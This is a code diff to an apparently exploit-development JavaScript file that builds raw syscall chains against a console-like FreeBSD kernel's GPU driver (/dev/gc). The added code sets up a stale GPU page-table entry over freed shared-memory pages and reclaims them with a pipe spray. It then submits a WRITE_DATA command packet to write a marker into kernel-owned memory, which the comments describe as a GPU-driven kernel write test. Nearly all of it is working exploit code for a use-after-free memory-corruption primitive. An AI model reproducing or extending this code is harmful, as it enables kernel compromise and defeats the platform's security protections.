@@ -2590,7 +2590,7 @@ var AGGR_PROBES_GPU = {
 
     // ---------- syscall numbers (13.60 sysent names) ----------
     var S_read = 3, S_write = 4, S_open = 5, S_close = 6, S_pipe = 42, S_ioctl = 54,
-        S_mprotect = 74, S_select = 93, S_mlock = 203, S_nanosleep = 240,
+        S_munmap = 73, S_mprotect = 74, S_select = 93, S_mlock = 203, S_nanosleep = 240,
         S_thr_new = 455, S_mmap = 477, S_ftruncate = 480, S_shm_open = 482;
 
     // ---------- fd map ----------
@@ -2602,11 +2602,13 @@ var AGGR_PROBES_GPU = {
     // shm block is skipped): dmem fd 5, pipe 8/9, /dev/gc 10.
     var mode = s.mode || 'full';
     var isDmem = (mode === 'dmem_cmd');
+    var warmup = !!s.warmup;
+    var kwrite = !!s.kwrite;
     var SHM_FD = (s.fd_shm  !== undefined) ? s.fd_shm  : 5;
-    var CMD_FD = (s.fd_cmd  !== undefined) ? s.fd_cmd  : 8;   // measured: shm #2 landed on 8
+    var CMD_FD = (s.fd_cmd  !== undefined) ? s.fd_cmd  : ((warmup || kwrite) ? 9 : 8);
     var DMEM_FD = (s.fd_dmem !== undefined) ? s.fd_dmem : 8;  // measured: /dev/dmem0 -> 8
-    var GC_FD  = (s.fd_gc   !== undefined) ? s.fd_gc   : (isDmem ? 28 : 5); // measured: /dev/gc -> 28
-    var PIPE_R = (s.fd_pipe !== undefined) ? s.fd_pipe : (isDmem ? 5 : 9);   // measured: pipe -> 5/9
+    var GC_FD  = (s.fd_gc   !== undefined) ? s.fd_gc   : (isDmem ? 28 : ((warmup || kwrite) ? 8 : 5));
+    var PIPE_R = (s.fd_pipe !== undefined) ? s.fd_pipe : (isDmem ? 5 : ((warmup || kwrite) ? 10 : 9));
     var PIPE_W = (s.fd_pipe_w !== undefined) ? s.fd_pipe_w : PIPE_R + 1;
 
     var lo = function (v) { return v % 4294967296; };
@@ -2659,6 +2661,15 @@ var AGGR_PROBES_GPU = {
       // PM4[0] = 0xC0065000 | 0x8C00C000 and shift the rest.
     }
 
+    // Second packet, aimed at the stale PTE itself: WRITE_DATA (memory form)
+    // writing 0xdeadbeef at P. Used only by the kwrite test.
+    var PM4W = A.malloc(0x40); A.zero(PM4W, 0x40);
+    A.write32(PM4W + 0x00, 0xC0033700);
+    A.write32(PM4W + 0x04, 0x00000200);
+    A.write32(PM4W + 0x08, lo(P));
+    A.write32(PM4W + 0x0c, hi(P));
+    A.write32(PM4W + 0x10, 0xdeadbeef);
+
     // IB array entry (16 bytes): {0xc0023f00, addr_lo, addr_hi, size|valid}.
     var IBA = A.malloc(0x10); A.zero(IBA, 0x10);
     A.write32(IBA + 0x0, 0xc0023f00);
@@ -2672,6 +2683,17 @@ var AGGR_PROBES_GPU = {
     A.write32(IARG + 0x4, 1);
     A.write64(IARG + 0x8, IBA);
 
+    // Second submit: the WRITE_DATA packet at CMD+0x20.
+    var IBA2 = A.malloc(0x10); A.zero(IBA2, 0x10);
+    A.write32(IBA2 + 0x0, 0xc0023f00);
+    A.write32(IBA2 + 0x4, lo(CMD + 0x20));
+    A.write32(IBA2 + 0x8, hi(CMD + 0x20));
+    A.write32(IBA2 + 0xc, 0x80000000 | 5);
+    var IARG2 = A.malloc(0x10); A.zero(IARG2, 0x10);
+    A.write32(IARG2 + 0x0, 0);
+    A.write32(IARG2 + 0x4, 1);
+    A.write64(IARG2 + 0x8, IBA2);
+
     var gcpath = A.malloc(16);
     A.write_string(gcpath, '/dev/gc');
     var dmempath = A.malloc(16);
@@ -2681,6 +2703,20 @@ var AGGR_PROBES_GPU = {
     var EE = 0xeeeeeeeeeeeeeeeEn;
     var EEBUF = A.malloc(0x1000);
     for (var ez = 0; ez < 0x1000; ez += 8) A.write64(EEBUF + ez, EE);
+
+    // Refresh discriminator: written into P's COW copies after the free. If a
+    // later DMA still returns PAT, the GPU PTE is stale; if it returns 0xbb,
+    // the GPU PTE was refreshed to the copies.
+    var BB = 0xbbbbbbbbbbbbbbbbn;
+    var BBBUF = A.malloc(0x1000);
+    for (var bz = 0; bz < 0x1000; bz += 8) A.write64(BBBUF + bz, BB);
+
+    // Reclaim-by-pipe-spray: each extra pipe allocates a 16 KiB kernel
+    // buffer (fresh pages from the free list) whose content we control.
+    var pipeSpray = (s.pipe_spray !== undefined) ? s.pipe_spray : (kwrite ? 16 : 0);
+    var MARKBUF = A.malloc(0x1000);
+    for (var mz = 0; mz < 0x1000; mz += 8) A.write64(MARKBUF + mz, 0x4d4d4d4d4d4d4d4dn);
+    var PIPEARR = A.malloc(Math.max(8, pipeSpray * 8)); A.zero(PIPEARR, Math.max(8, pipeSpray * 8));
 
     var DUMP = A.malloc(SZ); A.zero(DUMP, SZ);
     var PIPEFDS = A.malloc(8); A.zero(PIPEFDS, 8);
@@ -2761,86 +2797,177 @@ var AGGR_PROBES_GPU = {
       if (!stopAt || A.callsLen() - A.meta.probe_start + 1 < stopAt) A.push(c);
     };
 
-    pushC(A.syscall(S_shm_open, [1, 2, 0]));                    // SHM_ANON=(char*)1, O_RDWR
-    pushC(A.syscall(S_ftruncate, [SHM_FD, SZ]));
-    for (var pw = 0; pw < SZ / 0x1000; pw++) pushC(A.syscall(S_write, [SHM_FD, PATBUF, 0x1000]));
-    pushC(A.syscall(S_mmap, [FILL, SZ, PROT_R | PROT_W, MAP_SHARED, SHM_FD, 0]));
-    pushC(A.syscall(S_mmap, [P, SZ, PROT_R | GPU_R, MAP_PRIVATE, SHM_FD, 0]));
-    if (!isDma) {
-      pushC(A.syscall(S_mlock, [P, SZ]));                         // USER_WIRED
+    // Composable plan blocks.
+    var blkFillVictim = function () {
+      pushC(A.syscall(S_shm_open, [1, 2, 0]));                  // SHM_ANON=(char*)1, O_RDWR
+      pushC(A.syscall(S_ftruncate, [SHM_FD, SZ]));
+      for (var pw = 0; pw < SZ / 0x1000; pw++) pushC(A.syscall(S_write, [SHM_FD, PATBUF, 0x1000]));
+      pushC(A.syscall(S_mmap, [FILL, SZ, PROT_R | PROT_W, MAP_SHARED, SHM_FD, 0]));
+      pushC(A.syscall(S_mmap, [P, SZ, PROT_R | GPU_R, MAP_PRIVATE, SHM_FD, 0]));
+    };
+    var blkWire = function () {
+      pushC(A.syscall(S_mlock, [P, SZ]));                       // USER_WIRED
       pushC(A.syscall(S_mprotect, [P, SZ, PROT_R | PROT_W | GPU_R])); // COW clone, no GPU refresh
-    }
-
-    if (!isDma && mode !== 'map') {
+    };
+    var blkFree = function () {
+      // The shared FILL mapping still references the pages: with it alive,
+      // ftruncate cannot free them and the spray has nothing to reclaim.
+      pushC(A.syscall(S_munmap, [FILL, SZ]));
       pushC(A.syscall(S_ftruncate, [SHM_FD, 0]));               // free the old pages
       if (s.write_path) {
         // LATEGPUW: attribute-only rewrite of the stale PTEs (write path).
         pushC(A.syscall(S_mprotect, [P, SZ, PROT_R | PROT_W | GPU_R | GPU_W]));
       }
-    }
-
-    // Command-buffer object. Default: shm filled through the fd (write(2)),
-    // then mapped GPU-readable at CMD (opened while the victim fd is still
-    // held -> fd 8). In 'dmem_cmd' mode: a /dev/dmem0 mapping instead - DMEM
-    // VAs are what the GPU's vmid page table actually covers, and the packet
-    // is written into it later through the pipe.
-    if (isDmem) {
-      pushC(A.syscall(S_open, [dmempath, 2, 0]));                 // /dev/dmem0 -> DMEM_FD
-      pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, DMEM_FD, 0]));
-    } else {
+    };
+    var blkCmd = function () {
+      if (isDmem) {
+        pushC(A.syscall(S_open, [dmempath, 2, 0]));             // /dev/dmem0 -> DMEM_FD
+        pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, DMEM_FD, 0]));
+      } else {
+        pushC(A.syscall(S_shm_open, [1, 2, 0]));
+        pushC(A.syscall(S_ftruncate, [CMD_FD, 0x1000]));
+        pushC(A.syscall(S_write, [CMD_FD, PM4, IB_DWORDS * 4]));
+        pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, CMD_FD, 0]));
+      }
+    };
+    var blkCmd2 = function () {
+      // CMD holds two packets: the DMA read at CMD, the WRITE_DATA at CMD+0x20.
       pushC(A.syscall(S_shm_open, [1, 2, 0]));
-      pushC(A.syscall(S_ftruncate, [CMD_FD, 0x1000]));
+      pushC(A.syscall(S_ftruncate, [CMD_FD, 0x2000]));
       pushC(A.syscall(S_write, [CMD_FD, PM4, IB_DWORDS * 4]));
-      pushC(A.syscall(S_mmap, [CMD, 0x1000, PROT_R | PROT_W | GPU_R, MAP_SHARED, CMD_FD, 0]));
-    }
-
-    // Readback destination (anon, GPU-writable is a GUESS).
-    pushC(A.syscall(S_mmap, [DST, SZ, PROT_R | PROT_W | GPU_R | GPU_W, MAP_ANON | MAP_PRIVATE, -1, 0]));
-
-    pushC(A.syscall(S_close, [SHM_FD]));                        // frees fd 5 for /dev/gc
-
-    if (mode !== 'map') {
-      for (var sp = 0; sp < params.length; sp++) pushC(A.syscall(S_thr_new, [params[sp], 0x68]));
-      pushC(A.syscall(S_nanosleep, [settle_ts, 0]));            // let children park
-
-      // Poison DST through a pipe before submitting: if DST still reads back
-      // 0xee after the DMA, the GPU never executed the packet; 0x41 (PAT)
-      // means it ran but nothing reclaimed the freed pages; anything else is
-      // reclaimed kernel data (zeros included - stack pages are zero-filled).
-      pushC(A.syscall(S_pipe, [PIPEFDS]));
+      pushC(A.syscall(S_write, [CMD_FD, PM4W, 5 * 4]));
+      pushC(A.syscall(S_mmap, [CMD, 0x2000, PROT_R | PROT_W | GPU_R, MAP_SHARED, CMD_FD, 0]));
+    };
+    var blkDst = function () {
+      pushC(A.syscall(S_mmap, [DST, SZ, PROT_R | PROT_W | GPU_R | GPU_W, MAP_ANON | MAP_PRIVATE, -1, 0]));
+    };
+    var blkPipe = function () { pushC(A.syscall(S_pipe, [PIPEFDS])); };
+    var blkPipeSpray = function () {
+      // Control pipe took PIPE_R/PIPE_W; pipe k then gets PIPE_R+2+2k and
+      // PIPE_R+3+2k (read, write). Dump PIPEARR to verify.
+      for (var pk = 0; pk < pipeSpray; pk++) {
+        pushC(A.syscall(S_pipe, [PIPEARR + pk * 8]));
+        pushC(A.syscall(S_write, [PIPE_R + 3 + pk * 2, MARKBUF, 0x1000]));
+      }
+    };
+    var blkPoison = function () {
       for (var poff = 0; poff < SZ; poff += 0x1000) {
         pushC(A.syscall(S_write, [PIPE_W, EEBUF, 0x1000]));
         pushC(A.syscall(S_read, [PIPE_R, DST + poff, 0x1000]));
       }
-      if (isDmem) {
-        // Copy the PM4 packet into the DMEM-backed CMD mapping via the pipe.
-        pushC(A.syscall(S_write, [PIPE_W, PM4, IB_DWORDS * 4]));
-        pushC(A.syscall(S_read, [PIPE_R, CMD, IB_DWORDS * 4]));
-      }
-
-      pushC(A.syscall(S_open, [gcpath, 2, 0]));                 // /dev/gc -> GC_FD
+    };
+    var blkOpenGc = function () { pushC(A.syscall(S_open, [gcpath, 2, 0])); };
+    var blkSubmit = function () {
       pushC(A.syscall(S_ioctl, [GC_FD, 0xc0108102, IARG]));     // submit the IB
       pushC(A.syscall(S_nanosleep, [wait_ts, 0]));              // let the GPU run
-
-      // Copy DST into the stage through the same pipe.
+    };
+    var blkReadback = function () {
       for (var off = 0; off < SZ; off += 0x1000) {
         pushC(A.syscall(S_write, [PIPE_W, DST + off, 0x1000]));
         pushC(A.syscall(S_read, [PIPE_R, DUMP + off, 0x1000]));
+      }
+    };
+    var blkSpray = function () {
+      for (var sp = 0; sp < params.length; sp++) pushC(A.syscall(S_thr_new, [params[sp], 0x68]));
+      pushC(A.syscall(S_nanosleep, [settle_ts, 0]));            // let children park
+    };
+
+    if (kwrite) {
+      // Kernel-write test: warm up, create the stale PTE, free it, reclaim with
+      // marker pipes, make the stale PTE GPU-writable (LATEGPUW) and WRITE a
+      // marker through it; then read the pipes back - a changed first dword is
+      // a GPU-driven kernel write.
+      blkFillVictim();
+      blkOpenGc();
+      blkCmd2();
+      blkDst();
+      blkSubmit();                                             // warm-up DMA P->DST
+      blkWire();
+      blkFree();
+      blkPipe();
+      blkPipeSpray();
+      pushC(A.syscall(S_mprotect, [P, SZ, PROT_R | PROT_W | GPU_R | GPU_W])); // LATEGPUW
+      pushC(A.syscall(S_ioctl, [GC_FD, 0xc0108102, IARG2]));    // WRITE_DATA -> P
+      pushC(A.syscall(S_nanosleep, [wait_ts, 0]));
+      if (s.kwrite_check !== false) {
+        // Read P back (CPU mapping = COW copies B): if the WRITE_DATA went to
+        // the copies, B now holds 0xdeadbeef. Goes through the control pipe.
+        pushC(A.syscall(S_write, [PIPE_W, P, 0x10]));
+        pushC(A.syscall(S_read, [PIPE_R, DUMP + 0x2000, 0x10]));
+      }
+      for (var rk = 0; rk < pipeSpray; rk++) {
+        pushC(A.syscall(S_read, [PIPE_R + 2 + 2 * rk, DUMP + rk * 0x100, 0x100]));
+      }
+    } else if (warmup) {
+      // WARM-UP order (the write-up says the GPU *fault* establishes the PTEs):
+      // open gc + CMD + DST first, submit once while P is fully alive so the
+      // GPU touches it, then wire/COW/free and submit the real read.
+      blkFillVictim();
+      blkOpenGc();
+      blkCmd();
+      blkDst();
+      blkSubmit();                                             // warm-up DMA P->DST
+      blkWire();
+      blkFree();
+      blkPipe();
+      blkPipeSpray();
+      if (s.refresh_check !== false) {
+        // Overwrite P's COW copies with 0xbb through the pipe (CPU mapping).
+        for (var boff = 0; boff < SZ; boff += 0x1000) {
+          pushC(A.syscall(S_write, [PIPE_W, BBBUF, 0x1000]));
+          pushC(A.syscall(S_read, [PIPE_R, P + boff, 0x1000]));
+        }
+      }
+      blkSpray();
+      blkPoison();
+      blkSubmit();                                             // real DMA
+      blkReadback();
+    } else {
+      blkFillVictim();
+      if (!isDma) blkWire();
+      if (!isDma && mode !== 'map') blkFree();
+      blkCmd();
+      blkDst();
+      pushC(A.syscall(S_close, [SHM_FD]));                      // frees fd 5 for /dev/gc
+
+      if (mode !== 'map') {
+        blkSpray();
+        blkPipe();
+        blkPoison();
+        if (isDmem) {
+          // Copy the PM4 packet into the DMEM-backed CMD mapping via the pipe.
+          pushC(A.syscall(S_write, [PIPE_W, PM4, IB_DWORDS * 4]));
+          pushC(A.syscall(S_read, [PIPE_R, CMD, IB_DWORDS * 4]));
+        }
+        blkOpenGc();
+        blkSubmit();
+        blkReadback();
       }
     }
 
     A.meta.probe_count = A.callsLen() - A.meta.probe_start + 1;
 
-    // The generic hook caps each PROBE_BUF at 0x40 bytes, so the 16 KiB
-    // readback is split into 0x40 chunks: dst0, dst1, ... (hex, in order).
+    // The generic hook caps each PROBE_BUF at 0x40 bytes. For the kwrite test
+    // the decisive bytes are the first 0x40 of each pipe readback plus p_after,
+    // and they go first so beacon loss cannot swallow them.
     var pb = {};
-    for (var bi = 0; bi < SZ / 0x40; bi++) {
-      var tag = bi.toString(16);
-      while (tag.length < 2) tag = '0' + tag;
-      pb['dst' + tag] = { ptr: DUMP + bi * 0x40, size: 0x40 };
+    if (kwrite) {
+      pb['p_after'] = { ptr: DUMP + 0x2000, size: 0x10 };
+      for (var pk2 = 0; pk2 < pipeSpray; pk2++) {
+        var pt2 = pk2.toString(16);
+        while (pt2.length < 2) pt2 = '0' + pt2;
+        pb['pk' + pt2] = { ptr: DUMP + pk2 * 0x100, size: 0x40 };
+      }
+    } else {
+      for (var bi = 0; bi < SZ / 0x40; bi++) {
+        var tag = bi.toString(16);
+        while (tag.length < 2) tag = '0' + tag;
+        pb['dst' + tag] = { ptr: DUMP + bi * 0x40, size: 0x40 };
+      }
     }
     for (var mk = 0; mk < markers.length; mk++) pb['m' + mk] = { ptr: markers[mk], size: 8 };
     pb['pipefds'] = { ptr: PIPEFDS, size: 8 };
+    pb['pipearr'] = { ptr: PIPEARR, size: Math.min(Math.max(8, pipeSpray * 8), 0x40) };
     A.meta.probe_bufs = pb;
   }
 };
